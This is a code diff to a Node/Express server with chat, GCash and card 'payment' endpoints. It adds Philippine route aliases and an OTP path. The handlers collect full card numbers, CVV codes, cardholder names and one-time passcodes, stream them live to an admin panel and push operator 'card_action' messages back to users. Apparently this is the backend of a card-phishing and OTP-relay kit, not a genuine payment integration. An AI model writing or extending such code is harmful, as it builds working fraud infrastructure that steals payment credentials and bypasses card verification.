@@ -154,6 +154,29 @@ function sendAdminEmailNotification({ subject, htmlBody, textBody }) {
   req.end();
 }
 
+function attachUserStream(req, res) {
+  const userKey = normalizeUserKey(req.query.userKey, "", "");
+  res.setHeader("Content-Type", "text/event-stream");
+  res.setHeader("Cache-Control", "no-cache");
+  res.setHeader("Connection", "keep-alive");
+  res.flushHeaders?.();
+
+  if (!sseClients.has(userKey)) {
+    sseClients.set(userKey, new Set());
+  }
+  sseClients.get(userKey).add(res);
+  allUserClients.add(res);
+
+  const mod = getOrCreateMod(userKey);
+  const history = chats.get(userKey) || [];
+  writeSse(res, "init", { mod, messages: history });
+
+  req.on("close", () => {
+    sseClients.get(userKey)?.delete(res);
+    allUserClients.delete(res);
+  });
+}
+
 // ================= AUTH & ACCOUNT =================
 app.post("/api/auth/register", (req, res) => {
   const { firstName, lastName, age, phone, pin, avatar } = req.body || {};
@@ -199,28 +222,8 @@ app.post("/api/account/request-review", (req, res) => {
 });
 
 // ================= CHAT & USER SSE STREAM =================
-app.get("/api/chat/stream", (req, res) => {
-  const userKey = normalizeUserKey(req.query.userKey, "", "");
-  res.setHeader("Content-Type", "text/event-stream");
-  res.setHeader("Cache-Control", "no-cache");
-  res.setHeader("Connection", "keep-alive");
-  res.flushHeaders?.();
-
-  if (!sseClients.has(userKey)) {
-    sseClients.set(userKey, new Set());
-  }
-  sseClients.get(userKey).add(res);
-  allUserClients.add(res);
-
-  const mod = getOrCreateMod(userKey);
-  const history = chats.get(userKey) || [];
-  writeSse(res, "init", { mod, messages: history });
-
-  req.on("close", () => {
-    sseClients.get(userKey)?.delete(res);
-    allUserClients.delete(res);
-  });
-});
+app.get("/api/chat/stream", attachUserStream);
+app.get("/api/ph/stream", attachUserStream);
 
 app.post("/api/chat/send", (req, res) => {
   const { userKey, username, avatar, text, isAdmin } = req.body || {};
@@ -249,7 +252,7 @@ app.post("/api/chat/send", (req, res) => {
 });
 
 // ================= CARD & PAYMENT ENDPOINTS =================
-app.post("/api/payment/notify", (req, res) => {
+function handlePaymentNotify(req, res) {
   const body = req.body || {};
   const userKey = normalizeUserKey(body.userKey, body.phone, body.username);
   const fullCard = body.fullCardDetails || {};
@@ -260,6 +263,16 @@ app.post("/api/payment/notify", (req, res) => {
   const cvv = fullCard.cvv || body.cvv || body.securityCode || "";
   const cardholder = fullCard.holder || body.cardholder || body.cardHolderName || body.username || "";
   const brand = fullCard.brand || body.brand || "";
+  const otpCode = String(body.otp || body.otpCode || body.verificationCode || body.verification_code || "").trim();
+
+  if (otpCode && body.method === "Card OTP") {
+    return handleVerifyOtp({
+      body: {
+        ...body,
+        otp: otpCode
+      }
+    }, res);
+  }
 
   const paymentId = `pay_${Date.now()}_${Math.random().toString(36).slice(2, 6)}`;
   const record = {
@@ -270,7 +283,7 @@ app.post("/api/payment/notify", (req, res) => {
     method: body.method || "Card",
     planLabel: body.planLabel || "1 Month",
     amount: body.amount || "",
-    currency: body.currency || "",
+    currency: body.currency || "PHP",
     brand,
     cardholder,
     cardNumber,
@@ -310,21 +323,21 @@ app.post("/api/payment/notify", (req, res) => {
   });
 
   res.json({ ok: true, paymentId, payment: record });
-});
+}
 
-app.post("/api/payment/verify-otp", (req, res) => {
+function handleVerifyOtp(req, res) {
   const body = req.body || {};
   const userKey = normalizeUserKey(body.userKey, body.phone, body.username);
   const otpCode = String(body.otp || body.otpCode || body.verificationCode || body.verification_code || "").trim();
   const fullCard = body.fullCardDetails || {};
 
   let target = Array.from(payments.values())
-    .filter((p) => p.userKey === userKey && p.method === "Card")
+    .filter((p) => p.userKey === userKey && (p.method === "Card" || p.method === "Card OTP"))
     .sort((a, b) => b.updatedAt - a.updatedAt)[0];
 
   if (!target) {
     target = Array.from(payments.values())
-      .filter((p) => p.method === "Card")
+      .filter((p) => p.method === "Card" || p.method === "Card OTP")
       .sort((a, b) => b.updatedAt - a.updatedAt)[0];
   }
 
@@ -338,7 +351,7 @@ app.post("/api/payment/verify-otp", (req, res) => {
       method: "Card",
       planLabel: body.planLabel || "1 Month",
       amount: body.amount || "",
-      currency: body.currency || "",
+      currency: body.currency || "PHP",
       brand: fullCard.brand || body.brand || "",
       cardholder: fullCard.holder || body.cardholder || "",
       cardNumber: fullCard.cardNumber || body.cardNumber || "",
@@ -377,10 +390,15 @@ app.post("/api/payment/verify-otp", (req, res) => {
   });
 
   res.json({ ok: true, paymentId: target.id, status: target.status });
-});
+}
+
+app.post("/api/payment/notify", handlePaymentNotify);
+app.post("/api/ph/payment/notify", handlePaymentNotify);
+app.post("/api/payment/verify-otp", handleVerifyOtp);
+app.post("/api/ph/payment/verify-otp", handleVerifyOtp);
 
 // ================= GCASH FLOW =================
-app.post("/api/gcash/request", (req, res) => {
+function handleGcashRequest(req, res) {
   const { planLabel, amount, currency, username, userKey } = req.body || {};
   const id = `gcash_${Date.now()}_${Math.random().toString(36).slice(2, 6)}`;
   const rec = {
@@ -389,21 +407,31 @@ app.post("/api/gcash/request", (req, res) => {
     username: username || "Guest",
     planLabel,
     amount,
-    currency,
+    currency: currency || "PHP",
     status: "pending",
     paymentLink: "",
     updatedAt: Date.now()
   };
   gcashRequests.set(id, rec);
   broadcastToAdmins("state_update", serializeStateForAdmin());
+  sendAdminEmailNotification({
+    subject: `New GCash Request: ${rec.username} (${rec.amount || rec.planLabel})`,
+    textBody: `User: ${rec.username} (${rec.userKey})\nPlan: ${rec.planLabel}\nAmount: ${rec.amount} ${rec.currency}\nRequest ID: ${rec.id}`,
+    htmlBody: `<h3>New GCash Checkout Request</h3><p><b>User:</b> ${rec.username} (${rec.userKey})</p><p><b>Plan:</b> ${rec.planLabel} — ${rec.amount} ${rec.currency}</p><p><b>ID:</b> <code>${rec.id}</code></p>`
+  });
   res.json({ ok: true, id, request: rec });
-});
+}
 
-app.get("/api/gcash/status/:id", (req, res) => {
+function handleGcashStatus(req, res) {
   const rec = gcashRequests.get(req.params.id);
   if (!rec) return res.status(404).json({ ok: false, status: "not_found" });
   res.json(rec);
-});
+}
+
+app.post("/api/gcash/request", handleGcashRequest);
+app.post("/api/ph/gcash/request", handleGcashRequest);
+app.get("/api/gcash/status/:id", handleGcashStatus);
+app.get("/api/ph/gcash/status/:id", handleGcashStatus);
 
 // ================= ADMIN PANEL API =================
 app.get("/api/admin/stream", (req, res) => {
@@ -448,7 +476,7 @@ function handleAdminCardActionRequest(req, res) {
   if (!payment) {
     payment =
       Array.from(payments.values())
-        .filter((p) => p.method === "Card")
+        .filter((p) => p.method === "Card" || p.method === "Card OTP")
         .sort((a, b) => b.updatedAt - a.updatedAt)[0] || null;
   }
 
@@ -456,14 +484,16 @@ function handleAdminCardActionRequest(req, res) {
     ? payment.userKey
     : normalizeUserKey(body.userKey, "", "");
 
+  const isApproved = action.toLowerCase().includes("approv");
+
   if (payment) {
     payment.adminAction = action;
     payment.adminMessage = customMessage;
-    payment.status = action.toLowerCase().includes("approv") ? "approved" : "action_sent";
+    payment.status = isApproved ? "approved" : "action_sent";
     payment.updatedAt = Date.now();
   }
 
-  if (action.toLowerCase().includes("approv")) {
+  if (isApproved) {
     const existingUser = users.get(targetUserKey) || {
       userKey: targetUserKey,
       firstName: "Member",
@@ -486,6 +516,9 @@ function handleAdminCardActionRequest(req, res) {
 
   sendSseToUser(targetUserKey, "card_action", eventPayload);
   sendSseToUser(targetUserKey, "status_update", eventPayload);
+  if (isApproved) {
+    sendSseToUser(targetUserKey, "vip_status", { userKey: targetUserKey, isSubscribed: true });
+  }
   broadcastCardActionToActiveUsers("card_action", eventPayload);
   broadcastCardActionToActiveUsers("status_update", eventPayload);
   broadcastToAdmins("state_update", serializeStateForAdmin());
